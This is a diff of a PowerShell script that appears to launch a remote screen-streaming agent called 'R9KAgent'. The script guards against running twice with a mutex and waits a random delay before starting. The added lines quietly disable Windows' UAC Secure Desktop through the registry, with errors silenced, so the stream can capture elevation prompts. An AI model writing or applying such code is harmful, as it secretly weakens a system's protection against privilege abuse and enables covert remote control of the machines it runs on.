@@ -105,6 +105,11 @@ $mutex = New-Object System.Threading.Mutex($false, $mutexName)
 if (-not $mutex.WaitOne(0)) { exit }
 Start-Sleep -Milliseconds (Get-Random -Minimum 1500 -Maximum 6000)
 
+# ⚠️ CORREÇÃO DO UAC: Desativa o Secure Desktop para a stream capturar o prompt
+try {
+    Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" -Name "PromptOnSecureDesktop" -Value 0 -Force -ErrorAction SilentlyContinue
+} catch {}
+
 if (-not ("R9KAgent" -as [type])) {
     Add-Type -ReferencedAssemblies System.Windows.Forms, System.Drawing -IgnoreWarnings @"
     using System;
